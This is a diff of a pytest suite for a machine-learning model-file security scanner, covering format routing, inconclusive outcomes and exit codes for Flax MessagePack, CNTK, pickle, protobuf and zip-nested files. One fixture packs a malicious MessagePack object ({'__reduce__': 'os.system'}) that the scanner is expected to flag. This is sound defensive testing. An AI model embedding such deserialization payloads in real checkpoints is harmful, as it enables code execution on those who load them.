     _require_msgpack()
+    member = tmp_path / "delayed-flax-cntk.jpg"
+    _write_delayed_flax_cntk_overlap(member)
+    assert member.stat().st_size < 10 * 1024 * 1024
+    path = member
+    location = str(member)
+    if archived:
+        path = tmp_path / "overlap.zip"
+        _create_misnamed_zip(path, {member.name: member.read_bytes()})
+        location = f"{path}:{member.name}"
+    else:
+        _assert_file_format_routes(member, "cntk")
 
-    payload = tmp_path / "delayed-flax-cntk.jpg"
-    _write_delayed_flax_cntk_overlap(payload)
+    result = scan_model_directory_or_file(str(path), cache_enabled=False)
 
-    assert payload.stat().st_size < 10 * 1024 * 1024
-    assert file_detection.detect_file_format(str(payload)) == "cntk"
-    assert file_detection.detect_file_format_from_magic(str(payload)) == "cntk"
-
-    result = scan_file(str(payload), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(payload), cache_scan_results=False)
-
-    assert result.scanner_name == "cntk"
-    assert result.success is False
-    assert "cntk_bounded_read_incomplete" not in result.metadata.get("scan_outcome_reasons", [])
-    assert "flax_msgpack_routing_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert any(check.name == "MessagePack Routing Analysis Incomplete" for check in result.checks)
-    assert core_module.determine_exit_code(aggregate) == 2
-
-
-def test_scan_file_preserves_inconclusive_flax_outcome_for_nested_strict_cntk_owner(tmp_path: Path) -> None:
-    _require_msgpack()
-
-    nested_payload = tmp_path / "delayed-flax-cntk.jpg"
-    _write_delayed_flax_cntk_overlap(nested_payload)
-    archive = tmp_path / "delayed-flax-cntk.zip"
-    _create_misnamed_zip(archive, {"delayed-flax-cntk.jpg": nested_payload.read_bytes()})
-
-    result = scan_file(str(archive), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(archive), cache_scan_results=False)
-
-    assert result.scanner_name == "zip"
-    assert any(check.name == "MessagePack Routing Analysis Incomplete" for check in result.checks)
-    assert "flax_msgpack_routing_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert core_module.determine_exit_code(aggregate) == 2
+    assert result.scanner_names == (["zip"] if archived else ["cntk"])
+    metadata = result.file_metadata[str(path)]
+    assert {"cntk", "flax_msgpack"} <= set(metadata["scanner_dependency_ids"])
+    assert "flax_msgpack_routing_incomplete" in metadata["scan_outcome_reasons"]
+    assert "cntk_bounded_read_incomplete" not in metadata["scan_outcome_reasons"]
+    assert any(
+        check.name == "MessagePack Routing Analysis Incomplete"
+        and check.status == CheckStatus.FAILED
+        and check.location == location
+        for check in result.checks
+    )
+    assert not result.success
+    assert core_module.determine_exit_code(result) == 2
 
 
 def test_scan_file_fails_closed_when_flax_overlap_scanner_is_unavailable(
@@ -6336,6 +6123,21 @@ def test_scan_file_fails_closed_for_renamed_structural_msgpack_without_dependenc
     assert any(check.name == "msgpack Library Check" for check in result.checks)
 
 
+def _assert_flax_reducer_route(path: Path, location: str, owner: str = "flax_msgpack") -> None:
+    result = scan_file(str(path), config={"cache_enabled": False})
+
+    assert result.scanner_name == owner
+    assert not result.success
+    assert not any(check.name == "MessagePack Routing Analysis Limit" for check in result.checks)
+    assert any(
+        issue.rule_code == "S201"
+        and issue.severity == IssueSeverity.CRITICAL
+        and issue.details.get("suspicious_key") == "__reduce__"
+        and issue.location == location
+        for issue in result.issues
+    )
+
+
 def test_scan_file_routes_renamed_flax_stream_with_malicious_trailing_object(tmp_path: Path) -> None:
     _require_msgpack()
 
@@ -6345,11 +6147,7 @@ def test_scan_file_routes_renamed_flax_stream_with_malicious_trailing_object(tmp
         + flax_msgpack_scanner.msgpack.packb({"__reduce__": "os.system"}, use_bin_type=True)
     )
 
-    result = scan_file(str(checkpoint), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in result.issues)
+    _assert_flax_reducer_route(checkpoint, "root[msgpack_object_1]/__reduce__")
 
 
 @pytest.mark.parametrize("suffix", [".jpg", ".log", ".so", ".cact", ".onnx_data"])
@@ -6362,11 +6160,7 @@ def test_scan_file_routes_renamed_flax_stream_with_later_checkpoint_object(tmp_p
         + _pack_malicious_flax_checkpoint()
     )
 
-    result = scan_file(str(checkpoint), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in result.issues)
+    _assert_flax_reducer_route(checkpoint, "root[msgpack_object_1]/__reduce__")
 
 
 @pytest.mark.parametrize("leading_scalar", [None, 123, 91], ids=["nil", "json-object-byte", "json-array-byte"])
@@ -6383,11 +6177,7 @@ def test_scan_file_routes_renamed_flax_stream_with_leading_scalar_object(
 
     _assert_file_format_routes(checkpoint, "flax_msgpack")
 
-    result = scan_file(str(checkpoint), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in result.issues)
+    _assert_flax_reducer_route(checkpoint, "root[msgpack_object_1]/__reduce__")
 
 
 def test_scan_file_ignores_oversized_pickle_frame_near_match_in_flax_overlap(tmp_path: Path) -> None:
@@ -6412,18 +6202,24 @@ def test_scan_file_ignores_oversized_pickle_frame_near_match_in_flax_overlap(tmp
     assert not any(check.name == "Pickle Structural Tamper Check" for check in result.checks)
 
 
-@pytest.mark.parametrize("prefix", [b"I1\n.", b"cbuiltins\nstr\n.", b"\x80\x04."])
-def test_scan_file_routes_renamed_flax_stream_after_pickle_shaped_prefix(tmp_path: Path, prefix: bytes) -> None:
+@pytest.mark.parametrize(
+    ("prefix", "object_index"),
+    [
+        pytest.param(b"I1\n.", 4, id="protocol-0-int"),
+        pytest.param(b"cbuiltins\nstr\n.", 15, id="protocol-0-global"),
+        pytest.param(b"\x80\x04.", 3, id="empty-pickle-stack"),
+        pytest.param(pickle.dumps(None, protocol=4), 4, id="complete-protocol-4"),
+    ],
+)
+def test_scan_file_routes_renamed_flax_stream_after_pickle_shaped_prefix(
+    tmp_path: Path, prefix: bytes, object_index: int
+) -> None:
     _require_msgpack()
 
     checkpoint = tmp_path / "stream-pickle-prefix.jpg"
     checkpoint.write_bytes(prefix + _pack_malicious_flax_checkpoint())
 
-    result = scan_file(str(checkpoint), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in result.issues)
+    _assert_flax_reducer_route(checkpoint, f"root[msgpack_object_{object_index}]/__reduce__")
 
 
 @pytest.mark.parametrize("nested", [False, True], ids=["direct", "nested"])
@@ -6447,19 +6243,6 @@ def test_scan_file_complete_pickle_does_not_merge_inconclusive_flax(tmp_path: Pa
     assert result.success is True, json.dumps(result.to_dict(include_private_metadata=True), indent=2)
     assert "flax_msgpack_routing_incomplete" not in result.metadata.get("scan_outcome_reasons", [])
     assert not any(check.name == "MessagePack Routing Analysis Incomplete" for check in result.checks)
-
-
-def test_scan_file_still_detects_flax_after_complete_pickle_prefix(tmp_path: Path) -> None:
-    _require_msgpack()
-
-    checkpoint = tmp_path / "complete-pickle-prefix.jpg"
-    checkpoint.write_bytes(pickle.dumps(None, protocol=4) + _pack_malicious_flax_checkpoint())
-
-    result = scan_file(str(checkpoint), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in result.issues)
 
 
 def test_scan_file_preserves_pickle_findings_in_protocol0_flax_overlap(tmp_path: Path) -> None:
@@ -6490,10 +6273,7 @@ def test_scan_file_routes_nested_renamed_flax_stream_with_delimiter_like_scalar(
     archive = tmp_path / f"nested-leading-scalar-{leading_scalar}.zip"
     _create_misnamed_zip(archive, {"payload.jpg": nested_payload})
 
-    result = scan_file(str(archive), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "zip"
-    assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in result.issues)
+    _assert_flax_reducer_route(archive, f"{archive}:payload.jpg root[msgpack_object_1]/__reduce__", owner="zip")
 
 
 def test_scan_file_routes_nested_renamed_flax_stream_after_protocol0_pickle_prefix(tmp_path: Path) -> None:
@@ -6503,10 +6283,7 @@ def test_scan_file_routes_nested_renamed_flax_stream_after_protocol0_pickle_pref
     archive = tmp_path / "nested-protocol0-prefix.zip"
     _create_misnamed_zip(archive, {"payload.jpg": nested_payload})
 
-    result = scan_file(str(archive), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "zip"
-    assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in result.issues)
+    _assert_flax_reducer_route(archive, f"{archive}:payload.jpg root[msgpack_object_15]/__reduce__", owner="zip")
 
 
 @pytest.mark.parametrize(
@@ -6719,18 +6496,21 @@ def test_scan_file_does_not_raise_for_deep_json_array_near_match(tmp_path: Path)
     assert nested_result.success is True
 
 
-def test_scan_file_fails_closed_for_ambiguous_json_looking_stream_before_later_flax_root(tmp_path: Path) -> None:
+def test_scan_file_fails_closed_for_ambiguous_json_looking_stream_before_later_flax_root(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
     _require_msgpack()
+    monkeypatch.setattr(file_detection, "_FLAX_MSGPACK_PROBE_MAX_INLINE_SCALARS", 4096)
+    path = tmp_path / "json-looking-padding.jpg"
+    path.write_bytes(b"[" + b" " * 4096 + _pack_malicious_flax_checkpoint())
 
-    checkpoint = tmp_path / "json-looking-padding.jpg"
-    checkpoint.write_bytes(b"[" + b" " * (FLAX_MSGPACK_STRUCTURE_READ_BYTES + 100) + _pack_malicious_flax_checkpoint())
+    result = scan_model_directory_or_file(str(path), cache_enabled=False)
 
-    result = scan_file(str(checkpoint), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(checkpoint), cache_scan_results=False)
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.metadata["scan_outcome"] == "inconclusive"
-    assert core_module.determine_exit_code(aggregate) == 2
+    assert result.scanner_names == ["flax_msgpack"]
+    metadata = result.file_metadata[str(path)]
+    assert metadata["scan_outcome"] == "inconclusive"
+    assert "flax_msgpack_routing_incomplete" in metadata["scan_outcome_reasons"]
+    assert core_module.determine_exit_code(result) == 2
 
 
 @pytest.mark.parametrize("suffix", [".jpg", ".txt"])
@@ -6768,11 +6548,7 @@ def test_scan_file_routes_renamed_flax_state_wrapper_with_malicious_attribute(tm
         )
     )
 
-    result = scan_file(str(checkpoint), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in result.issues)
+    _assert_flax_reducer_route(checkpoint, "root/state/__reduce__")
 
 
 @pytest.mark.parametrize("suffix", [".jpg", ".flax"])
@@ -6805,34 +6581,31 @@ def test_scan_file_keeps_flax_analysis_when_payload_contains_embedded_format_sig
         )
     )
 
-    result = scan_file(str(checkpoint), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in result.issues)
+    _assert_flax_reducer_route(checkpoint, "root/__reduce__")
 
 
-def test_scan_file_routes_malicious_explicit_flax_suffix_to_flax_scanner(tmp_path: Path) -> None:
+@pytest.mark.parametrize(
+    "suffix",
+    [
+        ".flax",
+        ".ckpt",
+        ".checkpoint",
+        ".orbax-checkpoint",
+        ".txt",
+        ".md",
+        ".markdown",
+        ".rst",
+        ".ini",
+        ".cfg",
+        ".toml",
+        ".conf",
+    ],
+)
+def test_scan_file_routes_flax_reducer_under_native_checkpoint_and_text_suffixes(tmp_path: Path, suffix: str) -> None:
     _require_msgpack()
-
-    checkpoint = tmp_path / "malicious.flax"
+    checkpoint = tmp_path / f"malicious{suffix}"
     checkpoint.write_bytes(_pack_malicious_flax_checkpoint())
-
-    result = scan_file(str(checkpoint), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert any(issue.message == "Suspicious object attribute detected: __reduce__" for issue in result.issues)
-
-
-@pytest.mark.parametrize("suffix", [".ckpt", ".checkpoint", ".orbax-checkpoint"])
-def test_scan_file_routes_msgpack_checkpoint_overlap_suffixes_to_flax_scanner(tmp_path: Path, suffix: str) -> None:
-    _assert_flax_overlap_routed(tmp_path, suffix)
-
-
-@pytest.mark.parametrize("suffix", [".txt", ".md", ".markdown", ".rst", ".ini", ".cfg", ".toml", ".conf"])
-def test_scan_file_routes_malicious_flax_checkpoint_under_skipped_suffix(tmp_path: Path, suffix: str) -> None:
-    _assert_flax_overlap_routed(tmp_path, suffix)
+    _assert_flax_reducer_route(checkpoint, "root/__reduce__")
 
 
 @pytest.mark.parametrize(
@@ -6867,356 +6640,109 @@ def test_scan_file_keeps_bounded_utf8_tokenizer_text_out_of_flax_scanner(
     assert not any(check.name == "MessagePack Routing Analysis Incomplete" for check in result.checks)
 
 
+def test_scan_file_accepts_large_utf8_config_text(tmp_path: Path) -> None:
+    settings = tmp_path / "settings.conf"
+    line = "token=olá\n".encode()
+    settings.write_bytes((line * 4097).ljust(2 * 1024 * 1024 + 1))
+
+    result = scan_file(str(settings), config={"cache_enabled": False})
+
+    assert result.scanner_name == "unknown"
+    assert result.success is True
+
+
 @pytest.mark.parametrize(
-    ("filename", "line", "expected_scanner"),
-    [("merges.txt", "Ġtoken token\n", "text"), ("settings.conf", "token=olá\n", "unknown")],
-    ids=["bpe-merges", "conf"],
+    ("suffix", "large"),
+    [(".txt", False), (".jpg", False), (".jpg", True)],
+    ids=["text", "image", "over-2-mib"],
 )
-def test_scan_file_keeps_large_text_owner_text_out_of_flax_scanner(
-    tmp_path: Path,
-    filename: str,
-    line: str,
-    expected_scanner: str,
-) -> None:
-    text_path = tmp_path / filename
-    text_path.write_text(_build_large_text_owner_text(line), encoding="utf-8")
-
-    assert 2 * 1024 * 1024 < text_path.stat().st_size < 10 * 1024 * 1024
-    _assert_file_format_routes(text_path, "unknown")
-
-    result = scan_file(str(text_path), config={"cache_scan_results": False})
-
-    assert result.scanner_name == expected_scanner
-    assert result.success is True
-    assert not any(check.name == "MessagePack Routing Analysis Incomplete" for check in result.checks)
-
-
-def test_scan_file_keeps_nested_utf8_tokenizer_text_member_out_of_flax_scanner(tmp_path: Path) -> None:
-    archive = tmp_path / "tokenizer-bundle.zip"
-    _create_misnamed_zip(archive, {"tokenizer/merges.txt": "#version: 0.2\nĠ t\n".encode()})
-
-    result = scan_file(str(archive), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "zip"
-    assert result.success is True
-    assert not result.issues
-    assert not any(check.name == "MessagePack Routing Analysis Incomplete" for check in result.checks)
-    assert result.metadata["contents"] == [{"path": f"{archive}:tokenizer/merges.txt", "type": "text", "size": 19}]
-
-
-def test_scan_file_keeps_large_nested_tokenizer_text_member_out_of_flax_scanner(tmp_path: Path) -> None:
-    archive = tmp_path / "large-tokenizer-bundle.zip"
-    payload = _build_large_text_owner_text().encode("utf-8")
-    _create_misnamed_zip(archive, {"tokenizer/merges.txt": payload})
-
-    result = scan_file(str(archive), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "zip"
-    assert result.success is True
-    assert not result.issues
-    assert not any(check.name == "MessagePack Routing Analysis Incomplete" for check in result.checks)
-    assert result.metadata["contents"] == [
-        {"path": f"{archive}:tokenizer/merges.txt", "type": "text", "size": len(payload)}
-    ]
-
-
-def test_scan_file_fails_closed_for_printable_utf8_non_text_suffix_binary_candidate(tmp_path: Path) -> None:
+def test_printable_utf8_keeps_incomplete_messagepack_routing(tmp_path: Path, suffix: str, large: bool) -> None:
+    path = tmp_path / f"ambiguous{suffix}"
     payload = _build_printable_utf8_ambiguous_binary_route()
-    candidate = tmp_path / "ambiguous.jpg"
-    candidate.write_bytes(payload)
+    if large:
+        payload *= (2 * 1024 * 1024) // len(payload) + 1
+    path.write_bytes(payload)
 
-    _assert_file_format_routes(candidate, "flax_msgpack")
+    _assert_file_format_routes(path, "flax_msgpack")
+    report = scan_model_directory_or_file(str(path), cache_enabled=False)
 
-    result = scan_file(str(candidate), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(candidate), cache_scan_results=False)
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert result.metadata["scan_outcome"] == "inconclusive"
-    assert "flax_msgpack_routing_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert any(check.name == "MessagePack Routing Analysis Incomplete" for check in result.checks)
-    assert core_module.determine_exit_code(aggregate) == 2
-
-
-def test_scan_file_fails_closed_for_printable_utf8_invalid_json_protobuf_candidate(tmp_path: Path) -> None:
-    payload = _build_printable_utf8_protobuf_candidate_route()
-    candidate = tmp_path / "ambiguous.json"
-    candidate.write_bytes(payload)
-
-    _assert_file_format_routes(candidate, PROTOBUF_MODEL_CANDIDATE_FORMAT)
-
-    result = scan_file(str(candidate), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(candidate), cache_scan_results=False)
-
-    assert result.success is False
-    assert result.metadata["scan_outcome"] == "inconclusive"
-    assert any(
-        reason
-        in {
-            "onnx_tentative_candidate_analysis_unavailable",
-            "onnx_tentative_candidate_parse_incomplete",
-            "coreml_analysis_incomplete",
-        }
-        for reason in result.metadata["scan_outcome_reasons"]
-    )
-    assert core_module.determine_exit_code(aggregate) == 2
-
-
-def test_scan_file_fails_closed_for_printable_utf8_text_suffix_binary_candidate(tmp_path: Path) -> None:
-    payload = _build_printable_utf8_ambiguous_binary_route()
-    candidate = tmp_path / "ambiguous.txt"
-    candidate.write_bytes(payload)
-
-    _assert_file_format_routes(candidate, "flax_msgpack")
-
-    result = scan_file(str(candidate), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(candidate), cache_scan_results=False)
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert result.metadata["scan_outcome"] == "inconclusive"
-    assert "flax_msgpack_routing_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert core_module.determine_exit_code(aggregate) == 2
-
-
-@pytest.mark.parametrize("filename", ["ambiguous.txt", "settings.conf"])
-@pytest.mark.parametrize(
-    "prefix",
-    [b" ", b":", b":\n", b": a\n", b"a:\n"],
-    ids=["space", "colon-inline", "colon-newline", "colon-space-value", "key-colon"],
-)
-def test_scan_file_fails_closed_for_prefixed_text_suffix_messagepack_candidate(
-    tmp_path: Path,
-    filename: str,
-    prefix: bytes,
-) -> None:
-    payload = prefix + _build_printable_utf8_ambiguous_binary_route()
-    candidate = tmp_path / filename
-    candidate.write_bytes(payload)
-
-    _assert_file_format_routes(candidate, "flax_msgpack")
-
-    result = scan_file(str(candidate), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(candidate), cache_scan_results=False)
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert result.metadata["scan_outcome"] == "inconclusive"
-    assert "flax_msgpack_routing_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert core_module.determine_exit_code(aggregate) == 2
-
-
-def test_scan_file_fails_closed_for_key_prefixed_line_broken_text_suffix_messagepack_candidate(
-    tmp_path: Path,
-) -> None:
-    payload = b"key:\n" + _build_line_broken_printable_utf8_ambiguous_binary_route()
-    candidate = tmp_path / "ambiguous.conf"
-    candidate.write_bytes(payload)
-
-    _assert_file_format_routes(candidate, "flax_msgpack")
-
-    result = scan_file(str(candidate), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(candidate), cache_scan_results=False)
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert result.metadata["scan_outcome"] == "inconclusive"
-    assert "flax_msgpack_routing_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert core_module.determine_exit_code(aggregate) == 2
+    assert "flax_msgpack" in report.scanner_names
+    assert_incomplete_messagepack(report, path, str(path))
 
 
 @pytest.mark.parametrize(
-    ("filename", "payload_factory"),
+    ("member", "prefix"),
     [
-        ("ambiguous.txt", _build_printable_utf8_protobuf_candidate_route),
-        ("settings.conf", _build_printable_utf8_protobuf_candidate_route),
+        ("payload.jpg", b""),
+        ("models/ambiguous.conf", b": a\n"),
+        ("models/ambiguous.conf", b"a:\n"),
+        ("models/ambiguous.conf", b"key:\n"),
     ],
-    ids=["utf8-txt", "utf8-conf"],
+    ids=["image", "colon-value", "key-colon", "line-broken"],
 )
-def test_scan_file_fails_closed_for_printable_text_suffix_protobuf_candidate(
-    tmp_path: Path,
-    filename: str,
-    payload_factory: Callable[[], bytes],
-) -> None:
-    payload = payload_factory()
-    candidate = tmp_path / filename
-    candidate.write_bytes(payload)
-
-    _assert_file_format_routes(candidate, PROTOBUF_MODEL_CANDIDATE_FORMAT)
-
-    result = scan_file(str(candidate), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(candidate), cache_scan_results=False)
-
-    assert result.success is False
-    assert result.metadata["scan_outcome"] == "inconclusive"
-    assert any(
-        reason
-        in {
-            "onnx_tentative_candidate_analysis_unavailable",
-            "onnx_tentative_candidate_parse_incomplete",
-            "coreml_analysis_incomplete",
-        }
-        for reason in result.metadata["scan_outcome_reasons"]
+def test_zip_keeps_incomplete_messagepack_member(tmp_path: Path, member: str, prefix: bytes) -> None:
+    stream = (
+        _build_line_broken_printable_utf8_ambiguous_binary_route()
+        if prefix == b"key:\n"
+        else _build_printable_utf8_ambiguous_binary_route()
     )
-    assert core_module.determine_exit_code(aggregate) == 2
+    payload = prefix + stream
+    path = tmp_path / "ambiguous.zip"
+    _create_misnamed_zip(path, {member: payload})
+
+    report = scan_model_directory_or_file(str(path), cache_enabled=False)
+
+    location = f"{path}:{member}"
+    metadata = report.file_metadata[str(path)]
+    assert "zip" in report.scanner_names
+    assert "zip_analysis_incomplete" in metadata["scan_outcome_reasons"]
+    assert metadata["contents"] == [{"path": location, "type": "flax_msgpack", "size": len(payload)}]
+    assert_incomplete_messagepack(report, path, location)
 
 
-@pytest.mark.parametrize("filename", ["ascii.txt", "ascii.conf"])
-def test_scan_file_keeps_printable_ascii_text_suffix_protobuf_tag_near_match_out_of_protobuf_candidate(
-    tmp_path: Path,
-    filename: str,
-) -> None:
-    payload = _build_printable_ascii_protobuf_candidate_route()
-    candidate = tmp_path / filename
-    candidate.write_bytes(payload)
-
-    _assert_file_format_routes(candidate, "unknown")
-
-    result = scan_file(str(candidate), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(candidate), cache_scan_results=False)
-
-    assert result.scanner_name == "unknown"
-    assert result.success is True
-    assert result.metadata.get("scan_outcome") is None
-    assert core_module.determine_exit_code(aggregate) == 0
-
-
-@pytest.mark.parametrize("filename", ["ascii-varint.txt", "ascii-varint.conf"])
-def test_scan_file_keeps_printable_ascii_text_suffix_protobuf_varint_near_match_out_of_protobuf_candidate(
-    tmp_path: Path,
-    filename: str,
-) -> None:
-    payload = (b"(h benign ascii text\n") * 4097
-    candidate = tmp_path / filename
-    candidate.write_bytes(payload)
-
-    _assert_file_format_routes(candidate, "unknown")
-
-    result = scan_file(str(candidate), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(candidate), cache_scan_results=False)
-
-    assert result.scanner_name == "unknown"
-    assert result.success is True
-    assert result.metadata.get("scan_outcome") is None
-    assert core_module.determine_exit_code(aggregate) == 0
-
-
-def test_scan_file_fails_closed_for_large_printable_utf8_non_text_suffix_binary_candidate(tmp_path: Path) -> None:
-    unit = _build_printable_utf8_ambiguous_binary_route()
-    payload = unit * ((2 * 1024 * 1024) // len(unit) + 1)
-    candidate = tmp_path / "ambiguous.jpg"
-    candidate.write_bytes(payload)
-
-    assert candidate.stat().st_size > 2 * 1024 * 1024
-    _assert_file_format_routes(candidate, "flax_msgpack")
-
-    result = scan_file(str(candidate), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(candidate), cache_scan_results=False)
-
-    assert result.scanner_name == "flax_msgpack"
-    assert result.success is False
-    assert result.metadata["scan_outcome"] == "inconclusive"
-    assert "flax_msgpack_routing_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert any(check.name == "MessagePack Routing Analysis Incomplete" for check in result.checks)
-    assert core_module.determine_exit_code(aggregate) == 2
-
-
-def test_scan_file_fails_closed_for_nested_printable_utf8_non_text_suffix_binary_candidate(tmp_path: Path) -> None:
-    payload = _build_printable_utf8_ambiguous_binary_route()
-    archive = tmp_path / "ambiguous-bundle.zip"
-    _create_misnamed_zip(archive, {"payload.jpg": payload})
-
-    result = scan_file(str(archive), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(archive), cache_scan_results=False)
-
-    assert result.scanner_name == "zip"
-    assert result.success is False
-    assert result.metadata["scan_outcome"] == "inconclusive"
-    assert "flax_msgpack_routing_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert "zip_analysis_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert any(
-        issue.message == "Flax MessagePack analysis incomplete because bounded routing inspection could not complete"
-        for issue in result.issues
-    )
-    assert result.metadata["contents"] == [
-        {"path": f"{archive}:payload.jpg", "type": "flax_msgpack", "size": len(payload)}
-    ]
-    assert core_module.determine_exit_code(aggregate) == 2
-
-
-@pytest.mark.parametrize(
-    "prefix",
-    [b": a\n", b"a:\n"],
-    ids=["colon-space-value", "key-colon"],
-)
-def test_scan_file_fails_closed_for_nested_structure_prefixed_text_suffix_messagepack_candidate(
-    tmp_path: Path,
-    prefix: bytes,
-) -> None:
-    payload = prefix + _build_printable_utf8_ambiguous_binary_route()
-    archive = tmp_path / "ambiguous-text-bundle.zip"
-    _create_misnamed_zip(archive, {"models/ambiguous.conf": payload})
-
-    result = scan_file(str(archive), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(archive), cache_scan_results=False)
-
-    assert result.scanner_name == "zip"
-    assert result.success is False
-    assert result.metadata["scan_outcome"] == "inconclusive"
-    assert "flax_msgpack_routing_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert "zip_analysis_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert result.metadata["contents"] == [
-        {"path": f"{archive}:models/ambiguous.conf", "type": "flax_msgpack", "size": len(payload)}
-    ]
-    assert core_module.determine_exit_code(aggregate) == 2
-
-
-def test_scan_file_fails_closed_for_nested_key_prefixed_line_broken_text_suffix_messagepack_candidate(
-    tmp_path: Path,
-) -> None:
-    payload = b"key:\n" + _build_line_broken_printable_utf8_ambiguous_binary_route()
-    archive = tmp_path / "ambiguous-line-bundle.zip"
-    _create_misnamed_zip(archive, {"models/ambiguous.conf": payload})
-
-    result = scan_file(str(archive), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(archive), cache_scan_results=False)
-
-    assert result.scanner_name == "zip"
-    assert result.success is False
-    assert result.metadata["scan_outcome"] == "inconclusive"
-    assert "flax_msgpack_routing_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert "zip_analysis_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert result.metadata["contents"] == [
-        {"path": f"{archive}:models/ambiguous.conf", "type": "flax_msgpack", "size": len(payload)}
-    ]
-    assert core_module.determine_exit_code(aggregate) == 2
-
-
-def test_scan_file_fails_closed_for_nested_printable_utf8_text_suffix_protobuf_candidate(tmp_path: Path) -> None:
+@pytest.mark.parametrize("filename", ["ambiguous.json", "ambiguous.txt", "settings.conf", "protobuf.zip"])
+def test_printable_utf8_protobuf_candidate_stays_incomplete(tmp_path: Path, filename: str) -> None:
+    path = tmp_path / filename
     payload = _build_printable_utf8_protobuf_candidate_route()
-    archive = tmp_path / "protobuf-text-bundle.zip"
-    _create_misnamed_zip(archive, {"models/ambiguous.txt": payload})
+    if path.suffix == ".zip":
+        _create_misnamed_zip(path, {"models/ambiguous.txt": payload})
+    else:
+        path.write_bytes(payload)
+        _assert_file_format_routes(path, PROTOBUF_MODEL_CANDIDATE_FORMAT)
 
-    result = scan_file(str(archive), config={"cache_scan_results": False})
-    aggregate = scan_model_directory_or_file(str(archive), cache_scan_results=False)
+    report = scan_model_directory_or_file(str(path), cache_enabled=False)
 
-    assert result.scanner_name == "zip"
-    assert result.success is False
-    assert result.metadata["scan_outcome"] == "inconclusive"
-    assert "zip_analysis_incomplete" in result.metadata["scan_outcome_reasons"]
-    assert any(
-        reason
-        in {
-            "onnx_tentative_candidate_analysis_unavailable",
-            "onnx_tentative_candidate_parse_incomplete",
-            "coreml_analysis_incomplete",
-        }
-        for reason in result.metadata["scan_outcome_reasons"]
-    )
-    assert result.metadata["contents"] == [
-        {"path": f"{archive}:models/ambiguous.txt", "type": "unknown", "size": len(payload)}
-    ]
-    assert core_module.determine_exit_code(aggregate) == 2
+    assert not report.success
+    assert determine_exit_code(report) == 2
+    metadata = report.file_metadata[str(path)]
+    assert metadata["scan_outcome"] == "inconclusive"
+    reasons = set(metadata["scan_outcome_reasons"])
+    assert reasons & {
+        "onnx_tentative_candidate_analysis_unavailable",
+        "onnx_tentative_candidate_parse_incomplete",
+        "coreml_analysis_incomplete",
+    }
+    if path.suffix == ".zip":
+        assert "zip" in report.scanner_names
+        assert "zip_analysis_incomplete" in reasons
+        location = f"{path}:models/ambiguous.txt"
+        assert metadata["contents"] == [{"path": location, "type": "unknown", "size": len(payload)}]
+        assert any(issue.location == location for issue in report.issues)
+
+
+@pytest.mark.parametrize("suffix", [".txt", ".conf"])
+@pytest.mark.parametrize("varint", [False, True], ids=["tag", "varint"])
+def test_printable_ascii_protobuf_near_match_is_clean(tmp_path: Path, suffix: str, varint: bool) -> None:
+    path = tmp_path / f"ascii{suffix}"
+    path.write_bytes(b"(h benign ascii text\n" * 4097 if varint else _build_printable_ascii_protobuf_candidate_route())
+
+    _assert_file_format_routes(path, "unknown")
+    result = scan_file(str(path), config={"cache_enabled": False})
